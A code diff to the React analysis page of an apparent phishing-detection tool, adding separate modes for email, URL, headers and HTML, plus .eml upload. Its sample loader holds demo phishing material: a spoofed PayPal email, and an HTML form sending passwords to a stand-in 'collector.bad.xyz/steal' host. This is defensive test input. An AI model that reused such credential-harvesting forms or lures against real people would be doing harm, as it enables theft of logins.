@@ -1,407 +1,326 @@
 import { useState } from 'react'
-import {
-  AlertCircle,
-  CheckCircle2,
-  FlaskConical,
-  Link2,
-  Loader2,
-  RotateCcw,
-  ShieldCheck,
-} from 'lucide-react'
-import { analyzeEmail } from '../api/client.js'
+import { useSearchParams } from 'react-router-dom'
+import { AlertCircle, CheckCircle2, FileUp, Loader2, ShieldAlert, ShieldCheck } from 'lucide-react'
+import { analyzeEmail, analyzeEml, analyzeMultimodal } from '../api/client.js'
 import AppSidebar from '../components/AppSidebar.jsx'
-import MultimodalPanel from '../components/MultimodalPanel.jsx'
-import VerdictBadge from '../components/VerdictBadge.jsx'
-import RiskGauge from '../components/RiskGauge.jsx'
 import ShapChart from '../components/ShapChart.jsx'
 
-const SAMPLE_EMAIL = {
-  subject: 'Urgent Account Verification',
-  sender: 'security@paypal-alert.xyz',
-  content: `Dear Customer,
+const NEU_CARD =
+  'rounded-2xl bg-[#EFEEE9] shadow-[8px_8px_18px_#d8d6ce,-8px_-8px_18px_#ffffff]'
+const NEU_INSET =
+  'rounded-xl bg-[#EFEEE9] shadow-[inset_3px_3px_7px_#d8d6ce,inset_-3px_-3px_7px_#ffffff] focus:outline-none focus:ring-2 focus:ring-[#54745A]/30'
+const NEU_BTN =
+  'rounded-xl bg-[#54745A] text-[#F6F5F0] shadow-[4px_4px_10px_#cfd0c9,-4px_-4px_10px_#ffffff] transition-all hover:bg-[#46614B] active:shadow-[inset_2px_2px_6px_#324735] disabled:opacity-60'
+const NEU_BTN_GHOST =
+  'rounded-xl bg-[#EFEEE9] text-[#434D44] shadow-[4px_4px_10px_#d8d6ce,-4px_-4px_10px_#ffffff] transition-all hover:text-[#202820] active:shadow-[inset_2px_2px_5px_#d8d6ce,inset_-2px_-2px_5px_#ffffff]'
 
-Your account will be suspended today. Verify your account immediately using the following link.
+const META = {
+  email: { title: 'Email Content', subtitle: 'Paste a message or upload an .eml file.' },
+  url: { title: 'URL Intelligence', subtitle: 'Inspect domain structure and lexical risk signals offline.' },
+  headers: { title: 'Email Headers', subtitle: 'Check From, Reply-To, and SPF/DKIM/DMARC records.' },
+  html: { title: 'HTML Status', subtitle: 'Statically inspect forms, password fields, and external actions.' },
+}
 
-http://example-login.com
-
-Regards,
-Security Team`,
+function parseHeadersText(raw) {
+  const headers = {}
+  raw
+    .split(/\r?\n/)
+    .map((l) => l.trim())
+    .filter(Boolean)
+    .forEach((line) => {
+      const idx = line.indexOf(':')
+      if (idx === -1) return
+      const key = line.slice(0, idx).trim()
+      const val = line.slice(idx + 1).trim()
+      if (!key || !val) return
+      if (!headers[key]) headers[key] = []
+      headers[key].push(val)
+    })
+  return Object.keys(headers).length ? headers : null
 }
 
 export default function AnalysisPage() {
-  const [mode, setMode] = useState('multimodal')
+  const [searchParams] = useSearchParams()
+  const mode = searchParams.get('mode') || 'email'
+  const info = META[mode] || META.email
+
   const [subject, setSubject] = useState('')
   const [sender, setSender] = useState('')
   const [content, setContent] = useState('')
+  const [emlFile, setEmlFile] = useState(null)
+  const [url, setUrl] = useState('')
+  const [headersText, setHeadersText] = useState('')
+  const [htmlContent, setHtmlContent] = useState('')
+
   const [loading, setLoading] = useState(false)
   const [error, setError] = useState('')
   const [result, setResult] = useState(null)
 
   const handleLoadSample = () => {
-    setSubject(SAMPLE_EMAIL.subject)
-    setSender(SAMPLE_EMAIL.sender)
-    setContent(SAMPLE_EMAIL.content)
     setError('')
+    if (mode === 'email') {
+      setSubject('Urgent Account Verification')
+      setSender('security@paypal-alert.xyz')
+      setContent(
+        'Dear Customer,\n\nYour PayPal account will be suspended today. Verify your account immediately at http://fake-paypal.xyz/login.'
+      )
+    } else if (mode === 'url') {
+      setUrl('http://192.0.2.10/login?verify=paypal-account')
+    } else if (mode === 'headers') {
+      setHeadersText(
+        'From: Security <security@paypal.com>\nReply-To: attacker@paypal-alert.xyz\nAuthentication-Results: mx.example.com; spf=fail; dkim=pass; dmarc=fail'
+      )
+    } else {
+      setHtmlContent(
+        '<form action="https://collector.bad.xyz/steal">\n  <input type="password" name="pw" />\n</form>\n<script>eval("x")</script>'
+      )
+    }
   }
 
   const handleClear = () => {
-    setSubject('')
-    setSender('')
-    setContent('')
     setError('')
     setResult(null)
+    if (mode === 'email') {
+      setSubject('')
+      setSender('')
+      setContent('')
+      setEmlFile(null)
+    } else if (mode === 'url') {
+      setUrl('')
+    } else if (mode === 'headers') {
+      setHeadersText('')
+    } else {
+      setHtmlContent('')
+    }
   }
 
   const handleSubmit = async (e) => {
     e.preventDefault()
-    if (content.trim().length < 5) {
-      setResult(null)
-      setError('Please paste the email content (at least 5 non-whitespace characters) before running analysis.')
-      return
-    }
-    setLoading(true)
     setError('')
     setResult(null)
+    setLoading(true)
     try {
-      const data = await analyzeEmail({ subject, sender, content })
-      setResult(data)
+      if (mode === 'email') {
+        if (emlFile) {
+          const data = await analyzeEml(emlFile, { url, htmlContent })
+          setResult({ kind: 'multimodal', data })
+        } else {
+          if (content.trim().length < 5) {
+            throw new Error('Paste email content (at least 5 characters) or upload an .eml file.')
+          }
+          const data = await analyzeEmail({ subject, sender, content })
+          setResult({ kind: 'email', data })
+        }
+      } else if (mode === 'url') {
+        if (!url.trim()) throw new Error('Enter a URL to inspect.')
+        const data = await analyzeMultimodal({ url: url.trim() })
+        setResult({ kind: 'multimodal', data })
+      } else if (mode === 'headers') {
+        const parsed = parseHeadersText(headersText)
+        if (!parsed) throw new Error('Paste at least one Header: Value line.')
+        const data = await analyzeMultimodal({ headers: parsed })
+        setResult({ kind: 'multimodal', data })
+      } else {
+        if (!htmlContent.trim()) throw new Error('Paste HTML markup to inspect.')
+        const data = await analyzeMultimodal({ html_content: htmlContent.trim(), url: url.trim() || null })
+        setResult({ kind: 'multimodal', data })
+      }
     } catch (err) {
-      setResult(null)
-      setError(
-        err.message ||
-          'Unable to reach the PhishGuard analysis API. Please verify the backend service is available.'
-      )
+      setError(err.message || 'Analysis failed. Verify the backend is running.')
     } finally {
       setLoading(false)
     }
   }
 
-  const cardAccentBorder =
-    result?.classification === 'PHISHING'
-      ? 'border-t-4 border-t-[#B85D50]'
-      : result?.classification === 'SUSPICIOUS'
-        ? 'border-t-4 border-t-[#C58A4B]'
-        : 'border-t-4 border-t-[#54745A]'
-
   return (
-    <div className="flex min-h-screen flex-col overflow-x-clip bg-[#F6F5F0] md:flex-row">
+    <div className="flex min-h-screen flex-col overflow-x-clip bg-[#EFEEE9] md:flex-row">
       <AppSidebar />
 
-      <main className="min-w-0 flex-1 px-4 py-6 sm:px-6 lg:px-12 lg:py-10">
-        <div className="mx-auto max-w-5xl">
-          {/* Header */}
-          <div className="border-b border-[#E8E7DF] pb-5 sm:pb-6">
-            <h1 className="text-2xl font-bold text-[#202820] sm:text-3xl">Multimodal Threat Analysis</h1>
-            <p className="mt-2 text-sm text-[#434D44]">
-              Inspect email content, .eml files, URL intelligence, headers (SPF/DKIM/DMARC), and static website HTML.
-            </p>
-            <div className="mt-4 inline-flex rounded-md border border-[#D5D3C8] bg-[#FCFBF8] p-1">
-              <button
-                type="button"
-                onClick={() => setMode('multimodal')}
-                className={`rounded-sm px-3.5 py-1.5 text-xs font-semibold transition-colors ${
-                  mode === 'multimodal'
-                    ? 'bg-[#54745A] text-[#F6F5F0]'
-                    : 'text-[#434D44] hover:text-[#202820]'
-                }`}
-              >
-                Multimodal (Email + URL + Header + HTML)
-              </button>
-              <button
-                type="button"
-                onClick={() => setMode('email')}
-                className={`rounded-sm px-3.5 py-1.5 text-xs font-semibold transition-colors ${
-                  mode === 'email'
-                    ? 'bg-[#54745A] text-[#F6F5F0]'
-                    : 'text-[#434D44] hover:text-[#202820]'
-                }`}
-              >
-                Quick Email (ML + SHAP)
-              </button>
-            </div>
-          </div>
+      <main className="min-w-0 flex-1 px-5 py-8 sm:px-8 lg:px-14 lg:py-12">
+        <div className="mx-auto max-w-3xl">
+          <header className="mb-8">
+            <h1 className="text-2xl font-semibold tracking-tight text-[#202820] sm:text-3xl">
+              {info.title}
+            </h1>
+            <p className="mt-1.5 text-sm text-[#5E685F]">{info.subtitle}</p>
+          </header>
 
-          {mode === 'multimodal' ? (
-            <div className="mt-6 sm:mt-7">
-              <MultimodalPanel />
-            </div>
-          ) : (
-            <>
-          {/* Input Section */}
-          <form
-            onSubmit={handleSubmit}
-            className="mt-6 rounded-sm border border-[#D5D3C8] bg-[#FCFBF8] p-4 shadow-xs sm:mt-7 sm:p-7"
-          >
-            <div className="grid gap-4 sm:grid-cols-2">
-              <div>
-                <label
-                  htmlFor="subject"
-                  className="mb-1.5 block text-xs font-semibold uppercase tracking-wider text-[#434D44]"
-                >
-                  Email Subject <span className="font-normal normal-case text-[#5E685F]">(optional)</span>
-                </label>
-                <input
-                  id="subject"
-                  type="text"
-                  maxLength={500}
-                  value={subject}
-                  onChange={(e) => setSubject(e.target.value)}
-                  placeholder="e.g. Urgent Account Verification"
-                  className="w-full rounded-sm border border-[#D5D3C8] bg-[#F6F5F0] px-3.5 py-2.5 text-sm text-[#202820] placeholder-[#6B746C] focus:border-[#54745A] focus:outline-none"
+          <form onSubmit={handleSubmit} className={`${NEU_CARD} p-6 sm:p-8`}>
+            {mode === 'email' && (
+              <div className="space-y-5">
+                <div className="grid gap-4 sm:grid-cols-2">
+                  <input
+                    type="text"
+                    value={subject}
+                    onChange={(e) => setSubject(e.target.value)}
+                    placeholder="Subject (optional)"
+                    className={`${NEU_INSET} w-full px-4 py-3 text-sm text-[#202820] placeholder-[#7B847C]`}
+                  />
+                  <input
+                    type="text"
+                    value={sender}
+                    onChange={(e) => setSender(e.target.value)}
+                    placeholder="Sender email (optional)"
+                    className={`${NEU_INSET} w-full px-4 py-3 text-sm text-[#202820] placeholder-[#7B847C]`}
+                  />
+                </div>
+                <textarea
+                  rows={7}
+                  value={content}
+                  onChange={(e) => setContent(e.target.value)}
+                  placeholder="Paste email body..."
+                  className={`${NEU_INSET} w-full resize-y px-4 py-3.5 text-sm leading-relaxed text-[#202820] placeholder-[#7B847C]`}
                 />
-              </div>
-
-              <div>
-                <label
-                  htmlFor="sender"
-                  className="mb-1.5 block text-xs font-semibold uppercase tracking-wider text-[#434D44]"
-                >
-                  Sender Email <span className="font-normal normal-case text-[#5E685F]">(optional)</span>
+                <label className="flex cursor-pointer items-center gap-2.5 text-xs text-[#5E685F]">
+                  <FileUp size={14} />
+                  <span>{emlFile ? emlFile.name : 'Or attach an .eml file'}</span>
+                  <input
+                    type="file"
+                    accept=".eml,message/rfc822"
+                    className="hidden"
+                    onChange={(e) => setEmlFile(e.target.files?.[0] || null)}
+                  />
                 </label>
-                <input
-                  id="sender"
-                  type="text"
-                  maxLength={320}
-                  value={sender}
-                  onChange={(e) => setSender(e.target.value)}
-                  placeholder="e.g. security@example-alert.xyz"
-                  className="w-full rounded-sm border border-[#D5D3C8] bg-[#F6F5F0] px-3.5 py-2.5 text-sm text-[#202820] placeholder-[#6B746C] focus:border-[#54745A] focus:outline-none"
-                />
-              </div>
-            </div>
-
-            <div className="mt-5">
-              <label
-                htmlFor="content"
-                className="mb-1.5 block text-xs font-semibold uppercase tracking-wider text-[#434D44]"
-              >
-                Email Content
-              </label>
-              <textarea
-                id="content"
-                rows={8}
-                maxLength={50000}
-                value={content}
-                onChange={(e) => setContent(e.target.value)}
-                aria-invalid={Boolean(error)}
-                aria-describedby={error ? 'analysis-error-alert' : undefined}
-                placeholder="Paste the full email body (plain text or HTML) here..."
-                className="w-full resize-y rounded-sm border border-[#D5D3C8] bg-[#F6F5F0] px-3.5 py-3 text-sm leading-relaxed text-[#202820] placeholder-[#6B746C] focus:border-[#54745A] focus:outline-none"
-              />
-            </div>
-
-            {error && (
-              <div
-                id="analysis-error-alert"
-                role="alert"
-                className="mt-4 flex items-start gap-2.5 rounded-sm border border-[#B85D50]/40 bg-[#B85D50]/10 px-4 py-3 text-sm text-[#8F3C31]"
-              >
-                <AlertCircle size={17} className="mt-0.5 shrink-0" />
-                <span className="break-words">{error}</span>
               </div>
             )}
 
-            <div className="mt-6 flex flex-col gap-3 sm:flex-row sm:flex-wrap sm:items-center sm:justify-between">
-              <div className="flex flex-col gap-2.5 sm:flex-row sm:items-center sm:gap-3">
+            {mode === 'url' && (
+              <input
+                type="text"
+                value={url}
+                onChange={(e) => setUrl(e.target.value)}
+                placeholder="https://example.com/login"
+                className={`${NEU_INSET} w-full px-4 py-3.5 text-sm text-[#202820] placeholder-[#7B847C]`}
+              />
+            )}
+
+            {mode === 'headers' && (
+              <textarea
+                rows={8}
+                value={headersText}
+                onChange={(e) => setHeadersText(e.target.value)}
+                placeholder={'From: security@paypal.com\nReply-To: attacker@evil.xyz\nAuthentication-Results: mx; spf=fail; dmarc=fail'}
+                className={`${NEU_INSET} w-full resize-y px-4 py-3.5 font-mono text-xs leading-relaxed text-[#202820] placeholder-[#7B847C]`}
+              />
+            )}
+
+            {mode === 'html' && (
+              <div className="space-y-4">
+                <input
+                  type="text"
+                  value={url}
+                  onChange={(e) => setUrl(e.target.value)}
+                  placeholder="Page URL (optional, for external domain comparison)"
+                  className={`${NEU_INSET} w-full px-4 py-3 text-sm text-[#202820] placeholder-[#7B847C]`}
+                />
+                <textarea
+                  rows={8}
+                  value={htmlContent}
+                  onChange={(e) => setHtmlContent(e.target.value)}
+                  placeholder={'<form action="https://example.org/login">\n  <input type="password" />\n</form>'}
+                  className={`${NEU_INSET} w-full resize-y px-4 py-3.5 font-mono text-xs leading-relaxed text-[#202820] placeholder-[#7B847C]`}
+                />
+              </div>
+            )}
+
+            {error && (
+              <div className="mt-5 flex items-center gap-2 rounded-xl bg-[#B85D50]/10 px-4 py-3 text-xs text-[#8F3C31]">
+                <AlertCircle size={15} className="shrink-0" />
+                <span>{error}</span>
+              </div>
+            )}
+
+            <div className="mt-6 flex flex-wrap items-center justify-between gap-3">
+              <div className="flex items-center gap-3">
                 <button
                   type="submit"
                   disabled={loading}
-                  className="inline-flex w-full items-center justify-center gap-2 rounded-md bg-[#54745A] px-5 py-2.5 text-sm font-medium text-[#F6F5F0] transition-colors hover:bg-[#3F5944] disabled:cursor-not-allowed disabled:opacity-70 sm:w-auto"
+                  className={`${NEU_BTN} inline-flex items-center gap-2 px-5 py-2.5 text-sm font-medium`}
                 >
-                  {loading ? (
-                    <>
-                      <Loader2 size={16} className="animate-spin" />
-                      Analysing...
-                    </>
-                  ) : (
-                    <>
-                      <ShieldCheck size={16} />
-                      Analyse Email
-                    </>
-                  )}
+                  {loading ? <Loader2 size={15} className="animate-spin" /> : <ShieldCheck size={15} />}
+                  {loading ? 'Analysing' : 'Analyse'}
                 </button>
-
                 <button
                   type="button"
                   onClick={handleClear}
-                  disabled={loading}
-                  className="inline-flex w-full items-center justify-center gap-1.5 rounded-md border border-[#D5D3C8] bg-[#FCFBF8] px-4 py-2.5 text-sm font-medium text-[#434D44] transition-colors hover:bg-[#E8E7DF] hover:text-[#202820] sm:w-auto"
+                  className={`${NEU_BTN_GHOST} px-4 py-2.5 text-sm font-medium`}
                 >
-                  <RotateCcw size={15} />
                   Clear
                 </button>
               </div>
-
               <button
                 type="button"
                 onClick={handleLoadSample}
-                disabled={loading}
-                className="inline-flex w-full items-center justify-center gap-1.5 rounded-md border border-[#C58A4B]/50 bg-[#C58A4B]/10 px-4 py-2.5 text-sm font-medium text-[#7C5020] transition-colors hover:bg-[#C58A4B]/20 sm:w-auto"
+                className="text-xs font-medium text-[#5E685F] underline-offset-4 hover:text-[#202820] hover:underline"
               >
-                <FlaskConical size={15} />
-                Try Sample Email
+                Load sample
               </button>
             </div>
           </form>
 
-          {/* Loading Skeleton */}
-          {loading && (
-            <div className="mt-8 rounded-sm border border-[#D5D3C8] bg-[#FCFBF8] p-10 text-center">
-              <Loader2 size={24} className="mx-auto animate-spin text-[#54745A]" />
-              <p className="mt-3 font-[Manrope] text-sm font-semibold text-[#202820]">
-                Running hybrid ML inference &amp; computing SHAP values...
-              </p>
-              <p className="mt-1 text-xs text-[#5E685F]">
-                Evaluating language patterns, URL structure, and sender indicators offline.
-              </p>
-            </div>
+          {result?.kind === 'email' && (
+            <section className={`${NEU_CARD} mt-8 p-6 sm:p-8`}>
+              <div className="flex items-baseline justify-between gap-4 border-b border-[#DDDBD2] pb-4">
+                <div>
+                  <p className="text-xs uppercase tracking-wider text-[#5E685F]">Verdict</p>
+                  <h2 className="mt-1 text-xl font-semibold text-[#202820]">{result.data.label}</h2>
+                </div>
+                <p className="text-2xl font-semibold text-[#202820]">
+                  {(result.data.model_probability * 100).toFixed(1)}%
+                </p>
+              </div>
+              <p className="mt-4 text-sm leading-relaxed text-[#434D44]">{result.data.explanation}</p>
+              {result.data.shap_contributions?.length > 0 && (
+                <div className="mt-6">
+                  <ShapChart contributions={result.data.shap_contributions} />
+                </div>
+              )}
+            </section>
           )}
 
-          {/* Result Section */}
-          {!loading && result && (
-            <section className="mt-8 space-y-6" aria-label="Analysis results">
-              {/* A + B: Prediction Card & Risk Score */}
-              <div className={`rounded-sm border border-[#D5D3C8] bg-[#FCFBF8] p-4 sm:p-7 ${cardAccentBorder}`}>
-                <div className="flex flex-col justify-between gap-4 border-b border-[#E8E7DF] pb-5 sm:flex-row sm:items-start">
-                  <div className="min-w-0">
-                    <VerdictBadge classification={result.classification} />
-                    <h2 className="mt-3 break-words text-xl font-bold text-[#202820] sm:text-2xl sm:whitespace-nowrap">
-                      {result.label}
-                    </h2>
-                    <p className="mt-1 text-xs text-[#5E685F]">
-                      Record #{result.id} &middot; Saved to security history &middot; Engine: {result.model_backend}
-                    </p>
-                  </div>
-
-                  {result.detected_signals?.length > 0 && (
-                    <div className="flex max-w-md flex-wrap gap-1.5 sm:justify-end">
-                      {result.detected_signals.slice(0, 4).map((sig, idx) => (
-                        <span
-                          key={idx}
-                          className="break-words rounded-sm border border-[#E8E7DF] bg-[#F6F5F0] px-2.5 py-1 text-[11px] font-medium text-[#434D44]"
-                        >
-                          {sig}
-                        </span>
-                      ))}
-                    </div>
-                  )}
+          {result?.kind === 'multimodal' && (
+            <section className={`${NEU_CARD} mt-8 p-6 sm:p-8`}>
+              <div className="flex items-baseline justify-between gap-4 border-b border-[#DDDBD2] pb-4">
+                <div>
+                  <p className="text-xs uppercase tracking-wider text-[#5E685F]">
+                    Result &middot; Uncertainty: {result.data.uncertainty_state}
+                  </p>
+                  <h2 className="mt-1 text-xl font-semibold uppercase text-[#202820]">
+                    {result.data.verdict}
+                  </h2>
                 </div>
-
-                <div className="mt-6">
-                  <RiskGauge
-                    riskScore={result.risk_score}
-                    modelProbability={result.model_probability}
-                    classification={result.classification}
-                  />
-                </div>
-              </div>
-
-              {/* C: SHAP Explanation */}
-              <div className="rounded-sm border border-[#D5D3C8] bg-[#FCFBF8] p-4 sm:p-7">
-                <div className="flex flex-col justify-between gap-2 border-b border-[#E8E7DF] pb-4 sm:flex-row sm:items-end">
-                  <div>
-                    <h3 className="text-lg font-bold text-[#202820]">SHAP Explanation</h3>
-                    <p className="mt-1 text-xs text-[#5E685F]">
-                      Exact feature attributions computed from the active model using TreeSHAP.
-                    </p>
-                  </div>
-                  {result.shap_base_value !== null && result.shap_base_value !== undefined && (
-                    <span className="text-xs text-[#5E685F]">
-                      Base value: <strong className="text-[#202820]">{result.shap_base_value.toFixed(4)}</strong>
-                    </span>
-                  )}
-                </div>
-
-                <div className="mt-5">
-                  <ShapChart contributions={result.shap_contributions} />
-                </div>
-
-                {result.top_tokens?.length > 0 && (
-                  <div className="mt-5 border-t border-[#E8E7DF] pt-4">
-                    <p className="mb-2 text-xs font-semibold uppercase tracking-wider text-[#5E685F]">
-                      Notable NLP Terms Detected
-                    </p>
-                    <div className="flex flex-wrap gap-2">
-                      {result.top_tokens.map((t) => {
-                        const risky = t.contribution >= 0
-                        return (
-                          <span
-                            key={t.token}
-                            className={`break-words rounded-sm border px-2.5 py-1 text-xs font-medium ${
-                              risky
-                                ? 'border-[#B85D50]/35 bg-[#B85D50]/8 text-[#8F3C31]'
-                                : 'border-[#54745A]/35 bg-[#54745A]/10 text-[#3B5540]'
-                            }`}
-                          >
-                            {t.token}{' '}
-                            <span className="opacity-75">
-                              ({risky ? '+' : ''}
-                              {t.contribution.toFixed(2)})
-                            </span>
-                          </span>
-                        )
-                      })}
-                    </div>
-                  </div>
+                {result.data.probability_phishing !== null && result.data.probability_phishing !== undefined && (
+                  <p className="text-2xl font-semibold text-[#202820]">
+                    {(result.data.probability_phishing * 100).toFixed(1)}%
+                  </p>
                 )}
               </div>
 
-              {/* D + E: Human-Readable Explanation & Recommended Action */}
-              <div className="grid gap-6 lg:grid-cols-2">
-                <div className="min-w-0 rounded-sm border border-[#D5D3C8] bg-[#FCFBF8] p-6">
-                  <h3 className="text-base font-bold text-[#202820]">
-                    Human-Readable Explanation
-                  </h3>
-                  <p className="mt-3 break-words text-sm leading-relaxed text-[#434D44]">
-                    {result.explanation}
-                  </p>
+              <p className="mt-4 text-sm text-[#434D44]">{result.data.explanation}</p>
 
-                  {result.extracted_urls?.length > 0 && (
-                    <div className="mt-5 border-t border-[#E8E7DF] pt-4">
-                      <p className="mb-2 text-xs font-semibold uppercase tracking-wider text-[#5E685F]">
-                        Extracted Links (Static Inspection Only)
-                      </p>
-                      <div className="space-y-2">
-                        {result.extracted_urls.map((u, idx) => (
-                          <div
-                            key={idx}
-                            className="rounded-sm border border-[#E8E7DF] bg-[#F6F5F0] px-3 py-2 text-xs"
-                          >
-                            <div className="flex items-center gap-1.5 break-all font-medium text-[#202820]">
-                              <Link2 size={12} className="shrink-0 text-[#5E685F]" />
-                              {u.url}
-                            </div>
-                            <p className="mt-1 text-[#5E685F]">
-                              Domain: <strong className="text-[#434D44]">{u.domain || 'unknown'}</strong>
-                              {u.risk_flags?.length ? ` · ${u.risk_flags.join(', ')}` : ''}
-                            </p>
-                          </div>
-                        ))}
+              {result.data.evidence?.length > 0 && (
+                <div className="mt-6 space-y-2.5">
+                  {result.data.evidence.map((ev, i) => (
+                    <div
+                      key={i}
+                      className="flex items-start gap-2.5 rounded-xl bg-[#EFEEE9] px-4 py-3 text-xs shadow-[inset_2px_2px_5px_#d8d6ce,inset_-2px_-2px_5px_#ffffff]"
+                    >
+                      {ev.direction === 'phishing' || ev.direction === 'inconsistent' ? (
+                        <ShieldAlert size={14} className="mt-0.5 shrink-0 text-[#B85D50]" />
+                      ) : (
+                        <CheckCircle2 size={14} className="mt-0.5 shrink-0 text-[#54745A]" />
+                      )}
+                      <div>
+                        <p className="font-semibold text-[#202820]">
+                          {ev.feature} <span className="font-normal uppercase text-[#5E685F]">({ev.modality})</span>
+                        </p>
+                        <p className="mt-0.5 text-[#434D44]">{ev.description}</p>
                       </div>
                     </div>
-                  )}
+                  ))}
                 </div>
-
-                <div className="min-w-0 rounded-sm border border-[#D5D3C8] bg-[#FCFBF8] p-6">
-                  <h3 className="text-base font-bold text-[#202820]">
-                    Recommended Action
-                  </h3>
-                  <ul className="mt-3 space-y-2.5">
-                    {result.recommendations?.map((rec, idx) => (
-                      <li key={idx} className="flex items-start gap-2.5 break-words text-sm leading-relaxed text-[#434D44]">
-                        <CheckCircle2
-                          size={16}
-                          className="mt-0.5 shrink-0 text-[#54745A]"
-                        />
-                        <span>{rec}</span>
-                      </li>
-                    ))}
-                  </ul>
-                </div>
-              </div>
+              )}
             </section>
-          )}
-            </>
           )}
         </div>
       </main>
